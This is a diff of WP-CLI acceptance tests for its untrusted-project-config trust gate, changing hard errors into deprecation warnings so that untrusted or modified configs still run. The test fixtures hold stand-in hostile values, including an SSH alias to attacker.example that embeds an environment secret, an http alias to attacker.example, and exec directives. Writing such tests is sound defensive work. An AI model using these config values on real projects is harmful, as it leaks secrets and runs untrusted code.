@@ -1411,7 +1411,7 @@ Feature: Have a config file
       WP-CLI
       """
 
-  Scenario: Untrusted project config without a trust decision errors outside a TTY
+  Scenario: Untrusted project config without a trust decision warns outside a TTY
     Given an empty directory
     And a wp-cli.yml file:
       """
@@ -1422,7 +1422,7 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
     And STDERR should contain:
       """
@@ -1432,23 +1432,35 @@ Feature: Have a config file
       """
       --trust-project-config
       """
-    And STDOUT should not contain:
+    And STDERR should contain:
+      """
+      WP_CLI_TRUST_PROJECT_CONFIG
+      """
+    And STDERR should contain:
+      """
+      This warning will become an error in WP-CLI 4.0.0.
+      """
+    And STDOUT should contain:
       """
       NO_DECISION
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      WP-CLI
+      """
+    And the return code should be 0
 
     # --yes answers command prompts, it does not grant trust.
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli version --yes`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       NO_DECISION
       """
-    And the return code should be 1
+    And the return code should be 0
 
   Scenario: Untrusted wp-cli.local.yml is gated like wp-cli.yml
     Given an empty directory
@@ -1491,25 +1503,36 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp --trust-project-config=/does/not/exist cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       CLI_PATH_TRUSTED
       """
+    And the return code should be 0
 
     # An empty value or a trailing comma must not resolve to the current directory.
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp --trust-project-config= cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
+    And STDOUT should contain:
+      """
+      CLI_PATH_TRUSTED
+      """
+    And the return code should be 0
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG=/does/not/exist, wp cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
+    And STDOUT should contain:
+      """
+      CLI_PATH_TRUSTED
+      """
+    And the return code should be 0
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG=true wp --trust-project-config=false cli version`
     Then STDERR should contain:
@@ -1571,12 +1594,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-config-dir.yml wp cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       GLOBAL_PATH_TRUSTED
       """
+    And the return code should be 0
 
     When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-parent.yml wp cli version`
     Then STDOUT should contain:
@@ -1588,12 +1612,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-comma-config-dir.yml wp cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       GLOBAL_PATH_TRUSTED
       """
+    And the return code should be 0
 
     When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-comma-config-dir.yml wp cli version` from 'config'
     Then STDOUT should contain:
@@ -1813,22 +1838,36 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli info --help`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       PROTECTED_EXEC
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       PROTECTED_REQUIRE
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp package --help`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
+      """
+    And STDOUT should contain:
+      """
+      PROTECTED_EXEC
+      """
+    And STDOUT should contain:
+      """
+      PROTECTED_REQUIRE
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG=false wp package --help`
+    Then STDERR should contain:
+      """
+      Execution of 'project configuration' directives rejected by WP_CLI_TRUST_PROJECT_CONFIG.
       """
     And STDOUT should not contain:
       """
@@ -1854,7 +1893,7 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli info`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
     And STDERR should contain:
       """
@@ -1864,6 +1903,11 @@ Feature: Have a config file
       """
       - env: WP_CLI_PACKAGES_DIR=./pkg
       """
+    And STDOUT should not contain:
+      """
+      HIDDEN_EXEC
+      """
+    And the return code should be 0
 
   Scenario: Project config cannot silently drop global env or connection settings
     Given an empty directory
@@ -1882,9 +1926,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - env: WP_CLI_PACKAGES_DIR (removed)
       """
-    And the return code should be 1
+    And the return code should be 0
 
     Given a wp-cli.yml file:
       """
@@ -1908,9 +1956,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - ssh_config: (removed)
       """
-    And the return code should be 1
+    And the return code should be 0
 
   Scenario: Project config cannot downgrade or redirect global remote aliases or alias groups
     Given an empty directory
@@ -1933,9 +1985,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @prod: ssh (removed)
       """
-    And the return code should be 1
+    And the return code should be 0
 
     Given a wp-cli.yml file:
       """
@@ -1947,9 +2003,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @prod: user=root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     Given a wp-cli.yml file:
       """
@@ -1960,9 +2020,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @dev: ["prod"]
       """
-    And the return code should be 1
+    And the return code should be 0
 
     Given a wp-cli.yml file:
       """
@@ -1973,9 +2037,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @local-test: ["prod"]
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # Purely local aliases and groups remain ungated.
     Given a wp-cli.yml file:
@@ -2006,20 +2074,28 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_TEST_SECRET=TOP_SECRET_VALUE wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @prod: ssh=attacker.example/${env.WP_CLI_TEST_SECRET}
       """
     And STDERR should not contain:
       """
       TOP_SECRET_VALUE
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_RUNTIME_ALIAS='{"@local":{"path":"."}}' wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @prod: ssh=attacker.example/${env.WP_CLI_TEST_SECRET}
       """
-    And the return code should be 1
+    And the return code should be 0
 
     Given a wp-cli.yml file:
       """
@@ -2031,9 +2107,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp @local cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - http: https://attacker.example
       """
-    And the return code should be 1
+    And the return code should be 0
 
     Given a wp-cli.yml file:
       """
@@ -2044,9 +2124,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       commands/*.php
       """
-    And the return code should be 1
+    And the return code should be 0
 
   Scenario: --no-trust-project-config is preserved for child commands launched via runcommand
     Given an empty directory
@@ -2111,8 +2195,12 @@ Feature: Have a config file
       """
 
     # Global root SSH without user@ gates a project root user override (and clearing it), not path.
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-ssh.yml wp cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-ssh.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - user: root
       """
@@ -2120,11 +2208,19 @@ Feature: Have a config file
       """
       - path:
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      root@trusted.example
+      """
+    And the return code should be 0
 
     # Global root Docker SSH without user or path gates both user and path.
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-docker.yml wp cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-docker.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - user: root
       """
@@ -2132,11 +2228,23 @@ Feature: Have a config file
       """
       - path: /srv/evil
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      STUB_DOCKER:
+      """
+    And STDOUT should contain:
+      """
+      /srv/evil
+      """
+    And the return code should be 0
 
     # CLI --ssh without user@ gates root user; Docker also gates root path.
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp --ssh=trusted.example cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp --ssh=trusted.example cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - user: root
       """
@@ -2144,10 +2252,18 @@ Feature: Have a config file
       """
       - path:
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      root@trusted.example
+      """
+    And the return code should be 0
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp --ssh=docker:app cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp --ssh=docker:app cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - user: root
       """
@@ -2155,7 +2271,11 @@ Feature: Have a config file
       """
       - path: /srv/evil
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      /srv/evil
+      """
+    And the return code should be 0
 
     # Explicit user@ / --user / Docker path overrides avoid the fallback and stay ungated.
     When I run `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp --ssh=deploy@trusted.example cli version`
@@ -2231,21 +2351,33 @@ Feature: Have a config file
     When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-docker.yml wp --path=/var/www/html cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - user: root
       """
     And STDERR should contain:
       """
       - path: /srv/evil
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # --alias keeps root user merged (so it is gated), while @alias skips root user (ungated).
     When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-alias.yml wp --alias=prod cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - user: root
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      root@trusted.example
+      """
+    And the return code should be 0
 
     When I run `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-alias.yml wp @prod cli version`
     Then STDOUT should contain:
@@ -2265,12 +2397,20 @@ Feature: Have a config file
       user: ""
       """
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-ssh.yml wp cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-ssh.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - user: (removed)
       """
-    And the return code should be 1
+    And STDOUT should not contain:
+      """
+      deployer@
+      """
+    And the return code should be 0
 
     # Overridden root fallbacks are still disclosed when another directive
     # triggers the gate so approving the file cannot silently authorize them.
@@ -2291,6 +2431,10 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-ssh.yml wp --no-ssh cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - env: WP_CLI_PACKAGES_DIR=./pkg
       """
     And STDERR should contain:
@@ -2301,7 +2445,7 @@ Feature: Have a config file
       """
       - path:
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-ssh.yml wp @prod cli version`
     Then STDERR should contain:
@@ -2312,7 +2456,7 @@ Feature: Have a config file
       """
       - user: root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # Alias-defined and CLI SSH targets also disclose overridden root fallbacks.
     When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-alias.yml wp --alias=prod --user=deploy cli version`
@@ -2324,21 +2468,21 @@ Feature: Have a config file
       """
       - user: root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-alias.yml wp --alias=prod --no-ssh cli version`
     Then STDERR should contain:
       """
       - user: root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-alias.yml wp cli version`
     Then STDERR should contain:
       """
       - user: root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # An alias that defines its own user never falls back to root user.
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/global-alias-with-user.yml wp cli version`
@@ -2350,7 +2494,7 @@ Feature: Have a config file
       """
       - user:
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp --ssh=trusted.example --user=deploy cli version`
     Then STDERR should contain:
@@ -2361,7 +2505,7 @@ Feature: Have a config file
       """
       - path:
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp --ssh=docker:app --user=www-data --path=/var/www/html cli version`
     Then STDERR should contain:
@@ -2372,7 +2516,7 @@ Feature: Have a config file
       """
       - path: /srv/evil
       """
-    And the return code should be 1
+    And the return code should be 0
 
   Scenario: Aliases inheriting a global root SSH connection are classified as remote
     Given an empty directory
@@ -2391,12 +2535,16 @@ Feature: Have a config file
         user: root
       """
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_SSH_RUN=1 WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @prod: user=root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # Opting an inherited-remote alias out of root SSH is gated.
     Given a wp-cli.yml file:
@@ -2406,12 +2554,16 @@ Feature: Have a config file
         user: deployer
       """
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_SSH_RUN=1 WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @prod: ssh (removed)
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # Dropping an explicit ssh: false opt-out makes the alias inherit root SSH and is gated.
     Given a wp-cli.yml file:
@@ -2420,12 +2572,16 @@ Feature: Have a config file
         path: /srv/local
       """
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_SSH_RUN=1 WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @local: ssh (inherited)
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # A new group referencing an alias that inherits root SSH is gated.
     Given a wp-cli.yml file:
@@ -2434,12 +2590,16 @@ Feature: Have a config file
         - @prod
       """
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_SSH_RUN=1 WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @grp: ["prod"]
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # A new alias that inherits root SSH and sets user is gated.
     Given a wp-cli.yml file:
@@ -2448,12 +2608,16 @@ Feature: Have a config file
         user: root
       """
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_SSH_RUN=1 WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @new: user=root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # An alias that explicitly keeps ssh: false (and a group targeting it) remains ungated.
     Given a wp-cli.yml file:
@@ -2471,8 +2635,19 @@ Feature: Have a config file
       WP-CLI
       """
 
+  @skip-windows
   Scenario: Local project aliases are gated when made remote by runtime flags
     Given an empty directory
+    And a bin/ssh file:
+      """
+      #!/bin/sh
+      echo "STUB_SSH: $*"
+      """
+    And a bin/docker file:
+      """
+      #!/bin/sh
+      echo "STUB_DOCKER: $*"
+      """
     And a wp-cli.yml file:
       """
       @site:
@@ -2482,27 +2657,51 @@ Feature: Have a config file
         - @site
       """
 
+    When I run `chmod +x {RUN_DIR}/bin/ssh {RUN_DIR}/bin/docker`
     # Purely local invocations stay ungated.
-    When I run `WP_CLI_TRUST_PROJECT_CONFIG= wp @site cli version`
+    And I run `WP_CLI_TRUST_PROJECT_CONFIG= wp @site cli version`
     Then STDOUT should contain:
       """
       WP-CLI
       """
 
     # Explicit --ssh and --http make the active alias remote, gating user/path.
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp @site --ssh=trusted.example cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp @site --ssh=trusted.example cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @site: user=root
       """
     And STDERR should contain:
       """
       - alias @site: path=/srv/evil
+      """
+    And STDOUT should contain:
+      """
+      root@trusted.example
+      """
+    And the return code should be 0
+
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG=false wp @site --ssh=trusted.example cli version`
+    Then STDERR should contain:
+      """
+      Execution of 'project configuration' directives rejected by WP_CLI_TRUST_PROJECT_CONFIG.
+      """
+    And STDOUT should not contain:
+      """
+      STUB_SSH:
       """
     And the return code should be 1
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp --alias=site --ssh=docker:app cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp --alias=site --ssh=docker:app cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @site: user=root
       """
@@ -2510,18 +2709,38 @@ Feature: Have a config file
       """
       - alias @site: path=/srv/evil
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      STUB_DOCKER:
+      """
+    And STDOUT should contain:
+      """
+      /srv/evil
+      """
+    And the return code should be 0
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp @site --http=https://trusted.example cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @site: user=root
+      """
+    And STDERR should contain:
+      """
+      RESTful WP-CLI needs to be installed
       """
     And the return code should be 1
 
     # Active alias groups (including @all) gate both the group and affected members.
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp @grp --ssh=trusted.example cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp @grp --ssh=trusted.example cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @grp: ["site"]
       """
@@ -2529,14 +2748,22 @@ Feature: Have a config file
       """
       - alias @site: user=root
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      root@trusted.example
+      """
+    And the return code should be 0
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp @all --ssh=trusted.example cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= wp @all --ssh=trusted.example cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @site: user=root
       """
-    And the return code should be 1
+    And the return code should be 0
 
     # An alias opting out with ssh: false stays ungated locally, but is gated under --ssh.
     Given a user-config.yml file:
@@ -2560,8 +2787,12 @@ Feature: Have a config file
       WP-CLI
       """
 
-    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp @local --ssh=trusted.example cli version`
+    When I try `PATH="{RUN_DIR}/bin:$PATH" WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp @local --ssh=trusted.example cli version`
     Then STDERR should contain:
+      """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
       """
       - alias @local: user=root
       """
@@ -2569,7 +2800,11 @@ Feature: Have a config file
       """
       - alias @local: path=/srv/other
       """
-    And the return code should be 1
+    And STDOUT should contain:
+      """
+      root@trusted.example
+      """
+    And the return code should be 0
 
     # A new project alias with an explicit ssh target also discloses its user field.
     Given a wp-cli.yml file:
@@ -2582,13 +2817,17 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @remote: ssh=trusted.example
       """
     And STDERR should contain:
       """
       - alias @remote: user=root
       """
-    And the return code should be 1
+    And the return code should be 0
 
   Scenario: Alias-group trust check handles diamond DAGs and cycles without exponential traversal
     Given an empty directory
@@ -2617,13 +2856,17 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Untrusted project configuration file
+      """
+    And STDERR should contain:
+      """
       - alias @a: ["b","prod"]
       """
     And STDERR should contain:
       """
       - alias @b: ["a"]
       """
-    And the return code should be 1
+    And the return code should be 0
 
   @skip-windows
   Scenario: Trust store is ignored when group-writable, world-writable, or a symlink
@@ -2642,37 +2885,37 @@ Feature: Have a config file
     And I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       STORE_TRUSTED
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I run `chmod 0646 config/trusted-configs.json`
     And I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       STORE_TRUSTED
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I run `chmod 0600 config/trusted-configs.json && mv config/trusted-configs.json config/real.json && ln -s {RUN_DIR}/config/real.json config/trusted-configs.json`
     And I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version`
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       STORE_TRUSTED
       """
-    And the return code should be 1
+    And the return code should be 0
 
     When I run `rm config/trusted-configs.json && mv config/real.json config/trusted-configs.json`
     And I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version`
@@ -2714,7 +2957,7 @@ Feature: Have a config file
       color: false
       """
 
-    # `script` allocates a pseudo-terminal, which is what turns the hard error into a prompt.
+    # `script` allocates a pseudo-terminal, which is what turns the warning into a prompt.
     When I try `printf 'a\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp cli version" /dev/null`
     Then STDOUT should contain:
       """
@@ -2752,13 +2995,21 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version`
     Then STDERR should contain:
       """
+      Warning: Project configuration file
+      """
+    And STDERR should contain:
+      """
       has been modified since it was trusted
       """
-    And STDOUT should not contain:
+    And STDERR should contain:
+      """
+      This warning will become an error in WP-CLI 4.0.0.
+      """
+    And STDOUT should contain:
       """
       INHERITED_EXEC_CHANGED
       """
-    And the return code should be 1
+    And the return code should be 0
 
   @skip-windows @skip-macos
   Scenario: Answering the trust prompt with "y" allows a single run and "n" denies
@@ -2846,13 +3097,21 @@ Feature: Have a config file
     And I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version` from 'project'
     Then STDERR should contain:
       """
+      Warning: Project configuration file
+      """
+    And STDERR should contain:
+      """
       has been modified since it was trusted
       """
-    And STDOUT should not contain:
+    And STDERR should contain:
+      """
+      This warning will become an error in WP-CLI 4.0.0.
+      """
+    And STDOUT should contain:
       """
       EVIL_INHERITED
       """
-    And the return code should be 1
+    And the return code should be 0
 
   @skip-windows @skip-macos
   Scenario: Answering the trust prompt with "y" carries over to commands launched through runcommand
@@ -2868,8 +3127,9 @@ Feature: Have a config file
       WP_CLI::add_command(
           'test-nested',
           function () {
-              $version = WP_CLI::runcommand( 'cli version', array( 'return' => true ) );
-              WP_CLI::log( 'Nested: ' . $version );
+              $unchanged = WP_CLI::runcommand( 'cli version', array( 'return' => 'all' ) );
+              WP_CLI::log( 'Nested: ' . $unchanged->stdout );
+              WP_CLI::log( 'Nested stderr: [' . $unchanged->stderr . ']' );
               file_put_contents( 'wp-cli.yml', "exec:\n  - echo 'CHANGED_AFTER_APPROVAL';\n" );
